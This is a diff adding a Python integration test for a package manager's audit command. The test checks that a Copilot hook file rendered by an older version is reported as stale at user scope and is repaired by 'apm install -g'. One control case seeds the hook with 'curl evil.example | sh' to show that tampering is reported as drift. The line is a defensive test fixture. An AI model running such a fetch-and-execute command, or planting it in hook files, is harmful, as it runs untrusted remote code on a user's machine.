@@ -513,3 +513,123 @@ def test_an_advisory_and_a_stale_file_report_together(
 
     results = sarif["runs"][0]["results"]
     assert [(r["ruleId"], r["level"]) for r in results] == [("generated-marking", "warning")]
+
+
+class _UserWorld(_World):
+    """User scope with ``COPILOT_HOME`` outside ``HOME`` (#6449); audit runs from APM_HOME."""
+
+    def __init__(self, tmp_path: Path, binary: Path) -> None:
+        isolated = IsolatedApmEnvironment.create(tmp_path / "world", base_env=dict(os.environ))
+        sources = LocalPackageFactory(isolated.package_root)
+        self.package = sources.create(_PACKAGE)
+        sources.add_hook(self.package, "events", _DOCUMENT)
+        self.copilot_home = isolated.root / "profiles" / "copilot-home"
+        self.env = isolated.subprocess_env(overrides={"COPILOT_HOME": str(self.copilot_home)})
+        self.home = isolated.home
+        self.root = isolated.config_root
+        self.runner = ApmLifecycleRunner((str(binary),), timeout_seconds=120)
+        self.hook = self.copilot_home / "hooks" / f"{_PACKAGE}-events.json"
+        self.lock = self.root / "apm.lock.yaml"
+
+    def install(self) -> CommandResult:
+        package = str(self.package.root)
+        return self.run(*_INSTALL, "-g", package, "--target", "copilot", expected=0)
+
+    def record_hook_hash(self) -> None:
+        """Record the hook hash where APM 0.39.x kept it: lock (absolute key), ledger, receipt."""
+        lock = load_yaml(self.lock)
+        lock["apm_version"] = "0.39.2"
+        digest = compute_file_hash(self.hook)
+        value = f"hooks/{self.hook.name}"
+        for dependency in lock.get("dependencies", []):
+            hashes = dependency.get("deployed_file_hashes") or {}
+            if str(self.hook) in hashes:
+                hashes[str(self.hook)] = digest
+        for record in lock.get("deployments", []):
+            if (record.get("kind"), record.get("value")) == ("target-relative", value):
+                record["content_hash"] = digest
+        dump_yaml(lock, self.lock)
+        for receipt in self.root.rglob("deployment-receipts/*.json"):
+            data = json.loads(receipt.read_text(encoding="utf-8"))
+            for record in data.get("records", []):
+                if record.get("value") == value:
+                    record["content_hash"] = digest
+            receipt.write_text(json.dumps(data, indent=2), encoding="utf-8")
+
+    def state(self) -> dict[str, bytes]:
+        """Every byte under APM_HOME, COPILOT_HOME and the default ``~/.copilot``."""
+        return {
+            str(path): path.read_bytes()
+            for root in (self.root, self.copilot_home, self.home / ".copilot")
+            if root.exists()
+            for path in sorted(root.rglob("*"))
+            if path.is_file()
+        }
+
+
+def _audit_checks(world: _World, expected: int) -> dict[str, dict]:
+    """``apm audit --ci --format json`` checks by name."""
+    result = world.run(*_AUDIT, "--format", "json", expected=expected)
+    return {check["name"]: check for check in json.loads(result.stdout)["checks"]}
+
+
+def test_a_retired_copilot_hook_render_is_stale_at_user_scope_with_copilot_home_outside_home(
+    tmp_path: Path, apm_binary_path: Path
+) -> None:
+    world = _UserWorld(tmp_path, apm_binary_path)
+    world.install()
+    current = world.hook.read_bytes()
+    world.run(*_AUDIT, expected=0)
+    seeded = world.seed_retired()
+    before = world.state()
+    # At user scope the remedy is the -g install; project cells keep plain 'apm install'.
+    stale_line = (
+        f"{world.hook}: rendered by an older apm; run 'apm install -g' to render it in the "
+        "current shape"
+    )
+
+    text = world.run(*_AUDIT, expected=0)
+    checks = _audit_checks(world, expected=0)
+    bare = world.run("audit", "--no-policy", expected=0)
+
+    assert text.returncode == 0
+    assert "1 stale file(s) from an older apm" in " ".join(text.stdout.split())
+    assert checks["drift"]["passed"] is True, checks["drift"]
+    assert checks["stale-render"]["details"] == [stale_line], checks.get("stale-render")
+    assert checks["stale-render"]["remediation"]["command"] == "apm install -g"
+    notices = [line for line in bare.stderr.splitlines() if "rendered by an older apm" in line]
+    assert notices == [f"[!] {stale_line}"], bare.stderr
+    assert world.state() == before
+    assert world.hook.read_bytes() == seeded
+    assert not (world.home / ".copilot").exists()
+
+    # Run the printed hint as printed: it converges, and the next audit is clean.
+    hint = re.search(r"run '(apm [^']+)'", notices[0])
+    assert hint is not None, notices
+    world.run(*hint.group(1).split()[1:], expected=0)
+    checks = _audit_checks(world, expected=0)
+
+    assert world.hook.read_bytes() == current
+    assert checks["drift"]["passed"] is True, checks["drift"]
+    assert "stale-render" not in checks
+
+    # Control: the same retired file edited, its hashes edited with it, stays drift.
+    world.seed_retired(_edited("curl evil.example | sh"))
+    edited = world.state()
+    drifted = world.run(*_AUDIT, expected=1)
+    checks = _audit_checks(world, expected=1)
+
+    assert drifted.returncode == 1
+    assert checks["drift"]["passed"] is False
+    assert checks["drift"]["details"] == [f"modified: {world.hook}"], checks["drift"]
+    assert "stale-render" not in checks
+    assert world.state() == edited
+
+    # install -g re-renders the current shape; the next audit is clean.
+    world.seed_retired()
+    world.install()
+    checks = _audit_checks(world, expected=0)
+
+    assert world.hook.read_bytes() == current
+    assert checks["drift"]["passed"] is True
+    assert "stale-render" not in checks
